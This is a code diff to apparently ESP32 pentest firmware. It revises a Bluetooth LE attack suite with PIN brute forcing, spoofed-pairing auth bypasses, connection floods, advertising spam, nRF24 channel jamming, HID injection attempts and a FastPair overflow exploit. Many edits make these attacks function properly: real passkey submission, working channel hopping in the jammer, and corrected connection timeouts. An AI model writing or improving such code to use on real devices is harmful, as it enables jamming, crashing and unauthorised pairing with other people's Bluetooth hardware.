@@ -14,6 +14,8 @@
 #include "BLE_Suite.h"
 #include "HFP_Exploit.h"
 #include "ble_common.h"
+#include "ble_death.h"
+#include "ble_names.h"
 #include "core/display.h"
 #include "core/mykeyboard.h"
 #include "core/radio_mem.h"
@@ -47,7 +49,7 @@ static NimBLEScan *g_pBLEScan = nullptr;
 static bool g_bleScanActive = false;
 
 // Device selection cache
-static SelectedDevice g_selectedDevice;
+SelectedDevice g_selectedDevice;
 
 static bool bleSuiteDelayEsc(uint32_t ms) {
     for (uint32_t elapsed = 0; elapsed < ms; elapsed += 20) {
@@ -117,7 +119,8 @@ ScannerData::~ScannerData() {
 }
 
 void ScannerData::addDevice(
-    const String &name, const String &address, int rssi, bool fastPair, bool hasHFP, uint8_t type
+    const String &name, const String &address, int rssi, bool fastPair, bool hasHFP, uint8_t type,
+    uint8_t addressType
 ) {
     if (xSemaphoreTake(mutex, 10 / portTICK_PERIOD_MS)) {
         bool isDuplicate = false;
@@ -125,6 +128,16 @@ void ScannerData::addDevice(
             if (deviceAddresses[i] == address) {
                 isDuplicate = true;
                 if (rssi > deviceRssi[i]) deviceRssi[i] = rssi;
+                // A later scan/response may know the real name; replace a
+                // placeholder MAC rather than keeping the first empty result.
+                if (name.length() && name != address &&
+                    (deviceNames[i] == deviceAddresses[i] || deviceNames[i].isEmpty())) {
+                    deviceNames[i] = name;
+                    if (snapshotCache) {
+                        delete snapshotCache;
+                        snapshotCache = nullptr;
+                    }
+                }
                 break;
             }
         }
@@ -135,6 +148,7 @@ void ScannerData::addDevice(
             deviceFastPair.push_back(fastPair);
             deviceHasHFP.push_back(hasHFP);
             deviceTypes.push_back(type);
+            deviceAddressTypes.push_back(addressType);
             foundCount++;
             dataVersion++;
 
@@ -147,10 +161,34 @@ void ScannerData::addDevice(
     }
 }
 
-DeviceSnapshot *ScannerData::getSnapshot() {
-    if (snapshotCache && (millis() - cacheTimestamp) < 1000) { return snapshotCache; }
+bool ScannerData::setDeviceName(int index, const String &name) {
+    bool changed = false;
+    if (xSemaphoreTake(mutex, 10 / portTICK_PERIOD_MS)) {
+        if (index >= 0 && index < (int)deviceNames.size() && name.length()) {
+            if (deviceNames[index] != name) {
+                deviceNames[index] = name;
+                dataVersion++;
+                if (snapshotCache) {
+                    delete snapshotCache;
+                    snapshotCache = nullptr;
+                }
+                changed = true;
+            }
+        }
+        xSemaphoreGive(mutex);
+    }
+    return changed;
+}
 
+DeviceSnapshot *ScannerData::getSnapshot() {
     if (xSemaphoreTake(mutex, 50 / portTICK_PERIOD_MS)) {
+        // The cache is only valid while nothing changed. Comparing dataVersion
+        // is what stops a renamed device from showing its MAC again on the next
+        // redraw (the old code trusted any cache younger than one second).
+        if (snapshotCache && snapshotCache->version == dataVersion) {
+            xSemaphoreGive(mutex);
+            return snapshotCache;
+        }
         if (snapshotCache) {
             delete snapshotCache;
             snapshotCache = nullptr;
@@ -166,6 +204,7 @@ DeviceSnapshot *ScannerData::getSnapshot() {
         snapshotCache->fastPair = deviceFastPair;
         snapshotCache->hfp = deviceHasHFP;
         snapshotCache->types = deviceTypes;
+        snapshotCache->addressTypes = deviceAddressTypes;
 
         cacheTimestamp = millis();
         xSemaphoreGive(mutex);
@@ -184,6 +223,7 @@ bool ScannerData::getDeviceInfo(int index, DeviceInfo &info) {
             info.hasFastPair = deviceFastPair[index];
             info.hasHFP = deviceHasHFP[index];
             info.deviceType = deviceTypes[index];
+            info.addressType = deviceAddressTypes[index];
             success = true;
         }
         xSemaphoreGive(mutex);
@@ -199,6 +239,7 @@ void ScannerData::clear() {
         deviceFastPair.clear();
         deviceHasHFP.clear();
         deviceTypes.clear();
+        deviceAddressTypes.clear();
         foundCount = 0;
         dataVersion++;
 
@@ -242,56 +283,8 @@ bool isBLEInitialized() {
 }
 
 //=============================================================================
-// v3.1: Expanded FastPair Model Database
+// FastPair model database shared with BLE Scan / sniffer (ble_names.cpp)
 //=============================================================================
-
-const FastPairModelInfo fastpair_models[] = {
-    {0x000047, "Pixel Buds Pro",         "Headphones"},
-    {0x000048, "Pixel Buds A-Series",    "Headphones"},
-    {0x0000E5, "Google Pixel Buds",      "Headphones"},
-    {0x0000C5, "Pixel Watch 2",          "Watch"     },
-    {0x0000C6, "Pixel Watch 3",          "Watch"     },
-    {0x00000A, "Galaxy Buds Live",       "Headphones"},
-    {0x0000F0, "Galaxy Buds2",           "Headphones"},
-    {0x0000B0, "Galaxy Buds2 Pro",       "Headphones"},
-    {0x0000A0, "Galaxy Buds FE",         "Headphones"},
-    {0x0000E1, "Galaxy Buds Live",       "Headphones"},
-    {0x0000E2, "Galaxy Buds Pro",        "Headphones"},
-    {0x0000C0, "Galaxy Buds3",           "Headphones"},
-    {0x0000C1, "Galaxy Watch 4",         "Watch"     },
-    {0x0000E3, "Galaxy Watch 4 Classic", "Watch"     },
-    {0x0000C2, "Galaxy Watch 5",         "Watch"     },
-    {0x0000E4, "Galaxy Watch 5 Pro",     "Watch"     },
-    {0x0000C3, "Galaxy Watch 6",         "Watch"     },
-    {0x0000C4, "Galaxy Watch Ultra",     "Watch"     },
-    {0x0000D1, "Galaxy Home",            "Speaker"   },
-    {0x0000D0, "Sony WF-1000XM5",        "Headphones"},
-    {0x0000E0, "Sony WH-1000XM5",        "Headphones"},
-    {0x0000E6, "Sony LinkBuds S",        "Headphones"},
-    {0x0000D2, "Sony SRS-XB100",         "Speaker"   },
-    {0x0000F5, "Bose QC Ultra",          "Headphones"},
-    {0x0000F6, "Bose QC Earbuds II",     "Headphones"},
-    {0x0000D4, "Bose SoundLink Flex",    "Speaker"   },
-    {0x0000EA, "Bose SoundLink Micro",   "Speaker"   },
-    {0x0000F7, "JBL Tune 230NC",         "Headphones"},
-    {0x0000D3, "JBL Flip 6",             "Speaker"   },
-    {0x0000E9, "JBL Go 3",               "Speaker"   },
-    {0x0000F8, "Nothing Ear (2)",        "Headphones"},
-    {0x0000E7, "Nothing Ear (1)",        "Headphones"},
-    {0x0000E8, "Nothing Ear (stick)",    "Headphones"},
-    {0x0000D5, "Marshall Emberton",      "Speaker"   },
-    {0x0000D6, "Google Nest Audio",      "Speaker"   },
-    {0x000006, "AirPods Pro",            "Headphones"},
-    {0xF00100, "Fun Device 1",           "Fun"       },
-    {0xF00101, "Fun Device 2",           "Fun"       },
-    {0xF00103, "Fun Device 3",           "Fun"       },
-    {0xF00104, "Fun Device 4",           "Fun"       },
-    {0xF00105, "Fun Device 5",           "Fun"       },
-    {0xF01011, "Prank Device 1",         "Prank"     },
-    {0xF38C02, "Prank Device 2",         "Prank"     },
-    {0xF00106, "Prank Device 3",         "Prank"     },
-    {0,        nullptr,                  nullptr     }
-};
 
 //=============================================================================
 // BLE State Manager - FIXED: Always init, handle deinit'd stack
@@ -323,9 +316,13 @@ bool BLEStateManager::initBLE(const String &name, int powerLevel) {
 }
 
 void BLEStateManager::deinitBLE(bool immediate) {
-    if (!bleInitialized) return;
-    if (immediate) cleanupAllClients();
-    NimBLEDevice::deinit(true);
+    (void)immediate;
+    if (!bleInitialized && !NimBLEDevice::isInitialized()) return;
+    // Always release clients before the stack disappears. Deleting the NimBLE
+    // host while a client pointer survives leaves dangling entries that the
+    // next cleanup walks into (use-after-free).
+    cleanupAllClients();
+    radioSafeBleDeinit();
     bleInitialized = false;
     currentDeviceName = "";
     g_pBLEScan = nullptr;
@@ -334,6 +331,12 @@ void BLEStateManager::deinitBLE(bool immediate) {
 
 void BLEStateManager::registerClient(NimBLEClient *client) {
     if (!client) return;
+    // Callers often register the client returned by
+    // attemptConnectionWithStrategies(), which already registered it. Keep the
+    // list unique or one delete leaves a dangling pointer behind.
+    for (auto *c : activeClients) {
+        if (c == client) return;
+    }
     activeClients.push_back(client);
 }
 
@@ -390,10 +393,10 @@ bool BLEAttackManager::connectToDevice(
     BLEStateManager::registerClient(pClient);
 
     if (useExploitHandshake) {
-        pClient->setConnectTimeout(12);
+        pClient->setConnectTimeout(12 * 1000);
         pClient->setConnectionParams(6, 6, 0, 100);
     } else {
-        pClient->setConnectTimeout(8);
+        pClient->setConnectTimeout(8 * 1000);
         pClient->setConnectionParams(12, 12, 0, 400);
     }
 
@@ -483,7 +486,7 @@ NimBLEClient *attemptConnectionWithStrategies(NimBLEAddress target, String &conn
     pClient = NimBLEDevice::createClient();
     if (pClient) {
         BLEStateManager::registerClient(pClient);
-        pClient->setConnectTimeout(12);
+        pClient->setConnectTimeout(12 * 1000);
         pClient->setConnectionParams(6, 6, 0, 100);
         if (pClient->connect(target, false)) {
             connectionMethod = "Aggressive connection";
@@ -508,7 +511,7 @@ NimBLEClient *attemptConnectionWithStrategies(NimBLEAddress target, String &conn
     pClient = NimBLEDevice::createClient();
     if (pClient) {
         BLEStateManager::registerClient(pClient);
-        pClient->setConnectTimeout(15);
+        pClient->setConnectTimeout(15 * 1000);
         pClient->setConnectionParams(12, 12, 0, 400);
         for (int attempt = 0; attempt < 3; attempt++) {
             if (pClient->connect(target, false)) {
@@ -539,7 +542,7 @@ NimBLEClient *attemptConnectionWithStrategies(NimBLEAddress target, String &conn
             NimBLEClient *pClient = NimBLEDevice::createClient();
             if (pClient) {
                 BLEStateManager::registerClient(pClient);
-                pClient->setConnectTimeout(8);
+                pClient->setConnectTimeout(8 * 1000);
                 if (pClient->connect(target, false)) {
                     connectionMethod = "HFP Exploit connection";
                     return pClient;
@@ -657,7 +660,7 @@ bool HIDExploitEngine::tryAppleMagicSpoof(NimBLEAddress target, HIDDeviceProfile
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(6);
+    pClient->setConnectTimeout(6 * 1000);
     pClient->setConnectionParams(12, 12, 0, 400);
     bool connected = pClient->connect(target, false);
 
@@ -691,7 +694,7 @@ bool HIDExploitEngine::tryWindowsHIDBypass(NimBLEAddress target, HIDDeviceProfil
         if (pClient) {
             BLEStateManager::registerClient(pClient);
 
-            pClient->setConnectTimeout(4);
+            pClient->setConnectTimeout(4 * 1000);
 
             if (attempt == 0) pClient->setConnectionParams(6, 6, 0, 100);
             else if (attempt == 1) pClient->setConnectionParams(200, 200, 0, 600);
@@ -731,7 +734,7 @@ bool HIDExploitEngine::tryAndroidJustWorks(NimBLEAddress target, HIDDeviceProfil
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(8);
+    pClient->setConnectTimeout(8 * 1000);
     pClient->setConnectionParams(12, 12, 0, 400);
     bool connected = pClient->connect(target, true);
 
@@ -764,7 +767,7 @@ bool HIDExploitEngine::tryBootProtocolInjection(NimBLEAddress target, HIDDeviceP
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(5);
+    pClient->setConnectTimeout(5 * 1000);
     pClient->setConnectionParams(6, 6, 0, 100);
     bool connected = pClient->connect(target, false);
 
@@ -809,7 +812,7 @@ bool HIDExploitEngine::tryRapidStateConfusion(NimBLEAddress target, HIDDevicePro
         if (pClient) {
             BLEStateManager::registerClient(pClient);
 
-            pClient->setConnectTimeout(1);
+            pClient->setConnectTimeout(1 * 1000);
             pClient->setConnectionParams(6, 6, 0, 100);
             bool connected = pClient->connect(target, false);
 
@@ -855,7 +858,7 @@ bool HIDExploitEngine::tryHIDReportPreconnection(NimBLEAddress target, HIDDevice
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(6);
+    pClient->setConnectTimeout(6 * 1000);
     bool connected = pClient->connect(target, false);
 
     if (connected) {
@@ -896,7 +899,7 @@ bool HIDExploitEngine::tryConnectionParameterAttack(NimBLEAddress target, HIDDev
         if (pClient) {
             BLEStateManager::registerClient(pClient);
 
-            pClient->setConnectTimeout(4);
+            pClient->setConnectTimeout(4 * 1000);
             pClient->setConnectionParams(paramSets[i][0], paramSets[i][1], paramSets[i][2], paramSets[i][3]);
 
             bool connected = pClient->connect(target, false);
@@ -939,7 +942,7 @@ bool HIDExploitEngine::trySecurityModeBypass(NimBLEAddress target, HIDDeviceProf
         NimBLEClient *pClient = NimBLEDevice::createClient();
         if (pClient) {
             BLEStateManager::registerClient(pClient);
-            pClient->setConnectTimeout(6);
+            pClient->setConnectTimeout(6 * 1000);
             bool connected = pClient->connect(target, true);
             if (connected) {
                 showAttackProgress("Security bypass successful!", TFT_GREEN);
@@ -972,7 +975,7 @@ bool HIDExploitEngine::tryAddressSpoofingAttack(NimBLEAddress target, HIDDeviceP
         NimBLEClient *pClient = NimBLEDevice::createClient();
         if (pClient) {
             BLEStateManager::registerClient(pClient);
-            pClient->setConnectTimeout(5);
+            pClient->setConnectTimeout(5 * 1000);
             bool connected = pClient->connect(target, false);
             if (connected) {
                 showAttackProgress("Address spoofing worked!", TFT_GREEN);
@@ -1004,7 +1007,7 @@ bool HIDExploitEngine::tryServiceDiscoveryHijack(NimBLEAddress target, HIDDevice
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(8);
+    pClient->setConnectTimeout(8 * 1000);
     bool connected = pClient->connect(target, false);
 
     if (connected) {
@@ -1269,12 +1272,12 @@ bool WhisperPairExploit::sendCryptoOverflowAttack(NimBLERemoteCharacteristic *kb
 
 bool WhisperPairExploit::testForVulnerability(NimBLERemoteCharacteristic *kbpChar) {
     if (!kbpChar) return false;
+    // Only a lost characteristic signal counts: a read that throws (device
+    // dropped the link or the attribute vanished). An empty read simply means
+    // the characteristic is write-only and proves nothing.
+    if (!kbpChar->canRead()) return false;
     try {
-        std::string response = kbpChar->readValue();
-        if (response.length() == 0) return true;
-        if (response.length() < 5) return true;
-        const uint8_t *data = (const uint8_t *)response.data();
-        if (data[0] != 0x00 || data[1] != 0x00) return true;
+        kbpChar->readValue();
     } catch (...) { return true; }
     return false;
 }
@@ -1337,34 +1340,41 @@ bool WhisperPairExploit::execute(NimBLEAddress target) {
         isVulnerable = testForVulnerability(pKbpChar) || isVulnerable;
     }
 
+    bool stillConnected = pClient->isConnected();
     pClient->disconnect();
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
     delay(300);
     cleanup.disable();
 
-    if (isVulnerable) {
+    // Success means the payload was actually written. A crash (target stopped
+    // responding) is reported as a possible impact, never assumed.
+    bool payloadDelivered = exploitSuccess || isVulnerable;
+    if (payloadDelivered) {
         std::vector<String> lines = {
-            "WHISPERPAIR EXPLOIT SUCCESS!",
+            "WHISPERPAIR EXPLOIT",
             "Connection: " + connectionMethod,
             "Handshake: " + String(handshakeOk ? "OK" : "FAILED"),
-            "Result: Device is VULNERABLE",
+            "Payload: ACCEPTED",
+            "Target: " + String(isVulnerable || !stillConnected ? "STOPPED RESPONDING" : "STILL ALIVE"),
             "",
-            "Device may have memory",
-            "corruption or state confusion"
+            "Crash is possible, not proven"
         };
-        showDeviceInfoScreen("EXPLOIT SUCCESS", lines, TFT_GREEN, TFT_BLACK);
+        showDeviceInfoScreen(
+            isVulnerable || !stillConnected ? "PAYLOAD + DROP" : "PAYLOAD DELIVERED", lines,
+            isVulnerable || !stillConnected ? TFT_ORANGE : TFT_GREEN, TFT_BLACK
+        );
         return true;
     } else {
         std::vector<String> lines = {
             "WHISPERPAIR EXPLOIT",
             "Connection: " + connectionMethod,
-            "Result: Device resisted",
+            "Result: payload rejected",
             "",
-            "Device may be patched or",
-            "has proper validation"
+            "Device validated or ignored",
+            "the write requests"
         };
-        showDeviceInfoScreen("EXPLOIT RESISTED", lines, TFT_RED, TFT_WHITE);
+        showDeviceInfoScreen("EXPLOIT FAILED", lines, TFT_RED, TFT_WHITE);
         return false;
     }
 }
@@ -2268,17 +2278,23 @@ bool AuthBypassEngine::attemptSpoofConnection(NimBLEAddress target, const String
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(8);
+    pClient->setConnectTimeout(8 * 1000);
     pClient->setConnectionParams(12, 12, 0, 400);
     bool connected = pClient->connect(target, true);
 
     if (connected) {
-        showAttackProgress("Spoof connection successful!", TFT_GREEN);
+        // A plain GATT connection is not an auth bypass. The bypass only exists
+        // if pairing (auth) also succeeds while impersonating another device.
+        bool authOk = pClient->secureConnection();
+        showAttackProgress(
+            authOk ? "Spoof + pairing accepted!" : "Connected, but auth was refused",
+            authOk ? TFT_GREEN : TFT_ORANGE
+        );
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
         cleanup.disable();
-        return true;
+        return authOk;
     }
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
@@ -2299,17 +2315,20 @@ bool AuthBypassEngine::forceRepairing(NimBLEAddress target) {
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(10);
+    pClient->setConnectTimeout(10 * 1000);
     bool connected = pClient->connect(target, false);
 
     if (connected) {
-        showAttackProgress("Forced pairing successful!", TFT_GREEN);
-        if (pClient->secureConnection()) showAttackProgress("Bonding established!", TFT_GREEN);
+        bool bonded = pClient->secureConnection();
+        showAttackProgress(
+            bonded ? "Re-pairing accepted!" : "Connected, but pairing was refused",
+            bonded ? TFT_GREEN : TFT_ORANGE
+        );
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
         cleanup.disable();
-        return true;
+        return bonded;
     }
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
@@ -2330,16 +2349,22 @@ bool AuthBypassEngine::exploitAuthBypass(NimBLEAddress target) {
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(8);
+    pClient->setConnectTimeout(8 * 1000);
     bool connected = pClient->connect(target, true);
 
     if (connected) {
-        showAttackProgress("Zero-key auth bypass worked!", TFT_GREEN);
+        // Auth bypass requires pairing to complete without a key. Plain
+        // connect() succeeds on most devices and proves nothing.
+        bool authOk = pClient->secureConnection();
+        showAttackProgress(
+            authOk ? "Zero-key pairing accepted!" : "Connected, but auth was required",
+            authOk ? TFT_GREEN : TFT_ORANGE
+        );
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
         cleanup.disable();
-        return true;
+        return authOk;
     }
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
@@ -2354,16 +2379,20 @@ bool AuthBypassEngine::exploitAuthBypass(NimBLEAddress target) {
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(10);
+    pClient->setConnectTimeout(10 * 1000);
     connected = pClient->connect(target, true);
 
     if (connected) {
-        showAttackProgress("Legacy pairing bypass worked!", TFT_GREEN);
+        bool authOk = pClient->secureConnection();
+        showAttackProgress(
+            authOk ? "Legacy pairing accepted!" : "Connected, but legacy auth was refused",
+            authOk ? TFT_GREEN : TFT_ORANGE
+        );
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
         cleanup.disable();
-        return true;
+        return authOk;
     }
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
@@ -2387,7 +2416,7 @@ bool MultiConnectionAttack::connectionFloodSingle(NimBLEAddress target, int time
 
     BLEStateManager::registerClient(pClient);
 
-    pClient->setConnectTimeout(timeout);
+    pClient->setConnectTimeout(timeout * 1000);
     bool connected = pClient->connect(target, false);
 
     if (connected) {
@@ -2471,8 +2500,10 @@ bool MultiConnectionAttack::advertisingSpam(std::vector<NimBLEAddress> targets) 
 
     BLEStateManager::deinitBLE(true);
     cleanup.disable();
-    showAttackResult(true, String("Sent " + String(spamCount) + " spam advertisements").c_str());
-    return true;
+    bool sent = spamCount > 0;
+    if (sent) showAttackResult(true, String("Sent " + String(spamCount) + " spam batches").c_str());
+    else showAttackResult(false, "No advertisement cycle completed");
+    return sent;
 }
 
 bool MultiConnectionAttack::nrf24JamAttack(int jamMode) {
@@ -2498,24 +2529,40 @@ bool MultiConnectionAttack::nrf24JamAttack(int jamMode) {
     bool success = startBLEJammer(bleMode);
 
     if (success) {
-        std::vector<String> lines = {
-            "BLE JAMMER ACTIVE",
-            "Mode: " + String(
-                           bleMode == BLE_JAM_ADV_CHANNELS ? "Advertising Channels"
-                           : bleMode == BLE_JAM_HOP_ADV    ? "Hopping Adv Channels"
-                           : bleMode == BLE_JAM_HOP_ALL    ? "Hopping All BLE Channels"
-                                                           : "Unknown"
-                       ),
-            "",
-            "Jamming BLE frequencies",
-            "Press any key to stop..."
-        };
-        showDeviceInfoScreen("BLE JAMMER", lines, TFT_ORANGE, TFT_WHITE);
+        // The jammer used to sit in a blocking info screen, which meant
+        // updateBLEJammer() never ran and the channel-hopping modes stayed on
+        // one frequency. Pump it here and show the real channel.
+        uint32_t lastPaint = 0;
+        unsigned long started = millis();
+        while (!check(EscPress) && !check(SelPress) && !check(AnyKeyPress)) {
+            updateBLEJammer();
+            if (millis() - lastPaint > 300) {
+                lastPaint = millis();
+                int ch = getCurrentBLEChannel();
+                tft.fillScreen(bruceConfig.bgColor);
+                drawMainBorderWithTitle("BLE Jammer");
+                tft.setTextSize(FP);
+                tft.setTextColor(bruceConfig.priColor, bruceConfig.bgColor);
+                tft.drawString(
+                    String("Mode: ") + (bleMode == BLE_JAM_ADV_CHANNELS  ? "Adv channels"
+                                        : bleMode == BLE_JAM_HOP_ADV    ? "Hop adv"
+                                        : bleMode == BLE_JAM_HOP_ALL    ? "Hop all"
+                                                                        : "Fixed"),
+                    12, 45, 1
+                );
+                tft.drawString("Channel: " + (ch >= 0 ? String(ch) : String("-")), 12, 62, 1);
+                tft.drawString("Time: " + String((millis() - started) / 1000) + "s", 12, 79, 1);
+                tft.setTextColor(getColorVariation(bruceConfig.priColor, 8, -1), bruceConfig.bgColor);
+                tft.drawString("Any key stops", 12, 100, 1);
+            }
+            vTaskDelay(pdMS_TO_TICKS(20));
+        }
         stopBLEJammer();
         cleanup.disable();
         showAttackResult(true, "BLE jamming stopped");
         return true;
     }
+
     showAttackResult(false, "Failed to start BLE jamming");
     return false;
 }
@@ -2552,8 +2599,8 @@ bool MultiConnectionAttack::jamAndConnect(NimBLEAddress target) {
         cleanup.disable();
 
         if (exploitSuccess) showAttackResult(true, "Jam & Connect exploit successful!");
-        else showAttackResult(true, "Connected but exploit failed");
-        return true;
+        else showAttackResult(false, "Connected, payload rejected");
+        return exploitSuccess;
     }
     showAttackResult(false, "Jam & Connect attack failed");
     return false;
@@ -2848,28 +2895,35 @@ bool PairingAttackServiceClass::bruteForcePIN(NimBLEAddress target) {
         if (bleSuiteDelayEsc(300)) break;
         if (!BLEStateManager::initBLE("Bruce-PINBrute", ESP_PWR_LVL_P9)) break;
         NimBLEDevice::setSecurityAuth(true, true, true);
+        NimBLEDevice::setSecurityIOCap(BLE_HS_IO_KEYBOARD_ONLY);
+        // The PIN is only tested if it is handed to the stack before pairing.
+        NimBLEDevice::setSecurityPasskey((uint32_t)strtoul(commonPins[i], nullptr, 10));
 
         NimBLEClient *pClient = NimBLEDevice::createClient();
         if (pClient) {
             BLEStateManager::registerClient(pClient);
-            pClient->setConnectTimeout(5);
+            pClient->setConnectTimeout(5 * 1000);
             if (pClient->connect(target, true)) {
-                showAttackProgress(String("Connected with PIN: " + String(commonPins[i])).c_str(), TFT_GREEN);
-                success = true;
+                // Connection alone proves nothing: request pairing so the stack
+                // actually submits the passkey.
+                bool paired = pClient->secureConnection();
+                if (paired) {
+                    showAttackProgress(String("Paired with PIN: " + String(commonPins[i])).c_str(), TFT_GREEN);
+                    success = true;
 
-                std::vector<String> lines = {
-                    "PIN BRUTE FORCE SUCCESS!",
-                    String("Target: ") + String(target.toString().c_str()),
-                    String("PIN: ") + String(commonPins[i]),
-                    "",
-                    "Device vulnerable to weak",
-                    "PIN authentication"
-                };
-                showDeviceInfoScreen("PIN CRACKED", lines, TFT_GREEN, TFT_BLACK);
-                pClient->disconnect();
-                BLEStateManager::unregisterClient(pClient);
-                NimBLEDevice::deleteClient(pClient);
-                break;
+                    std::vector<String> lines = {
+                        "PIN BRUTE FORCE SUCCESS",
+                        String("Target: ") + String(target.toString().c_str()),
+                        String("PIN: ") + String(commonPins[i]),
+                        "",
+                        "Pairing accepted this PIN",
+                    };
+                    showDeviceInfoScreen("PIN CRACKED", lines, TFT_GREEN, TFT_BLACK);
+                    pClient->disconnect();
+                    BLEStateManager::unregisterClient(pClient);
+                    NimBLEDevice::deleteClient(pClient);
+                    break;
+                }
             }
             BLEStateManager::unregisterClient(pClient);
             NimBLEDevice::deleteClient(pClient);
@@ -2878,7 +2932,7 @@ bool PairingAttackServiceClass::bruteForcePIN(NimBLEAddress target) {
     }
 
     cleanup.disable();
-    if (!success) showAttackResult(false, "All common PINs failed");
+    if (!success) showAttackResult(false, "All common PINs rejected");
     return success;
 }
 
@@ -2907,7 +2961,7 @@ bool DoSAttackServiceClass::connectionFlood(NimBLEAddress target) {
         NimBLEClient *pClient = NimBLEDevice::createClient();
         if (pClient) {
             BLEStateManager::registerClient(pClient);
-            pClient->setConnectTimeout(2);
+            pClient->setConnectTimeout(2 * 1000);
             bool connected = pClient->connect(target, false);
             if (connected) anySuccess = true;
             BLEStateManager::unregisterClient(pClient);
@@ -2965,8 +3019,10 @@ bool DoSAttackServiceClass::advertisingSpam(NimBLEAddress target) {
 
     pAdvertising->stop();
     cleanup.disable();
-    showAttackResult(true, String("Sent " + String(spamCount) + " spam advertisements").c_str());
-    return true;
+    bool sent = spamCount > 0;
+    if (sent) showAttackResult(true, String("Sent " + String(spamCount) + " advertisements").c_str());
+    else showAttackResult(false, "No advertisement was sent");
+    return sent;
 }
 
 //=============================================================================
@@ -3308,38 +3364,26 @@ std::vector<FastPairDeviceInfo> FastPairExploitEngine::scanForFastPairDevices(in
     if (!pScan) return discoveredDevices;
 
     pScan->setActiveScan(true);
-    pScan->setInterval(97);
-    pScan->setWindow(67);
+    pScan->setInterval(SCAN_INT);
+    pScan->setWindow(SCAN_WINDOW);
+    pScan->setMaxResults(0xFF);
 
     NimBLEScanResults results = pScan->getResults(duration * 1000, false);
 
     for (int i = 0; i < results.getCount(); i++) {
         const NimBLEAdvertisedDevice *device = results.getDevice(i);
-        String address = String(device->getAddress().toString().c_str());
-        String name = device->getName().c_str();
+        String name = bleAdvertisementLabel(device);
         int rssi = device->getRSSI();
 
-        bool hasFastPair = false;
-        if (device->haveServiceUUID()) {
-            std::string uuid = device->getServiceUUID().toString();
-            if (uuid.find("fe2c") != std::string::npos) hasFastPair = true;
-        }
+        uint32_t modelId = bleFastPairModelFromAdvertisement(device);
+        bool hasFastPair =
+            modelId != 0 || device->isAdvertisingService(NimBLEUUID((uint16_t)0xFE2C)) ||
+            device->getServiceData(NimBLEUUID((uint16_t)0xFE2C)).size() > 0;
 
-        uint32_t modelId = 0;
-        if (device->haveManufacturerData()) {
-            std::string manufData = device->getManufacturerData();
-            if (manufData.length() >= 3) {
-                const uint8_t *data = (const uint8_t *)manufData.data();
-                if (data[0] == 0x03 && data[1] == 0x03 && data[2] == 0x2C) {
-                    if (manufData.length() >= 7) { modelId = (data[6] << 16) | (data[7] << 8) | data[8]; }
-                }
-            }
-        }
-
-        if (hasFastPair || modelId != 0) {
+        if (hasFastPair) {
             FastPairDeviceInfo info;
             info.address = device->getAddress();
-            info.name = name.isEmpty() ? "Unknown FastPair" : name;
+            info.name = name.length() ? name : String("Unknown FastPair");
             info.rssi = rssi;
             info.supportsFastPair = hasFastPair;
             info.connected = false;
@@ -3448,27 +3492,28 @@ void FastPairExploitEngine::spamFastPairPopups(FastPairPopupType popupType, int 
 bool FastPairExploitEngine::testVulnerability(NimBLEAddress target) {
     showAttackProgress("Testing FastPair vulnerability...", TFT_CYAN);
 
-    bool vulnerable = false;
     bool hasService = testServiceDiscovery(target);
     bool hasAccess = testCharacteristicAccess(target);
     bool overflowPossible = testBufferOverflow(target);
     bool stateConfused = testStateConfusion(target);
-
-    vulnerable |= hasService | hasAccess | overflowPossible | stateConfused;
+    bool crashed = overflowPossible || stateConfused;
 
     std::vector<String> results = {
         "FASTPAIR VULNERABILITY TEST",
         "Target: " + String(target.toString().c_str()),
-        "Service Discovery: " + String(hasService ? "VULNERABLE" : "SAFE"),
-        "Characteristic Access: " + String(hasAccess ? "VULNERABLE" : "SAFE"),
-        "Buffer Overflow: " + String(overflowPossible ? "VULNERABLE" : "SAFE"),
-        "State Confusion: " + String(stateConfused ? "VULNERABLE" : "SAFE"),
+        "FastPair service: " + String(hasService ? "EXPOSED" : "NOT FOUND"),
+        "Writable characteristic: " + String(hasAccess ? "YES" : "NO"),
+        "Crashed on oversized write: " + String(overflowPossible ? "YES" : "NO"),
+        "Crashed on invalid state: " + String(stateConfused ? "YES" : "NO"),
         "",
-        "Overall: " + String(vulnerable ? "VULNERABLE" : "SAFE")
+        String(
+            crashed ? "Overall: POSSIBLY VULNERABLE"
+                    : (hasService ? "Overall: EXPOSED, NO CONFIRMED CRASH" : "Overall: NO FASTPAIR")
+        )
     };
 
-    showDeviceInfoScreen("TEST RESULTS", results, vulnerable ? TFT_ORANGE : TFT_GREEN, TFT_BLACK);
-    return vulnerable;
+    showDeviceInfoScreen("TEST RESULTS", results, crashed ? TFT_ORANGE : TFT_GREEN, TFT_BLACK);
+    return crashed;
 }
 
 //=============================================================================
@@ -3649,10 +3694,8 @@ void FastPairExploitEngine::createFastPairAdvertisement(uint8_t *buffer, uint32_
 }
 
 String FastPairExploitEngine::getDeviceTypeFromModelId(uint32_t modelId) {
-    for (int i = 0; fastpair_models[i].name != nullptr; i++) {
-        if (fastpair_models[i].modelId == modelId) { return String(fastpair_models[i].deviceType); }
-    }
-    return "Unknown";
+    String type = bleFastPairType(modelId);
+    return type.length() ? type : String("Unknown");
 }
 
 bool FastPairExploitEngine::testServiceDiscovery(NimBLEAddress target) {
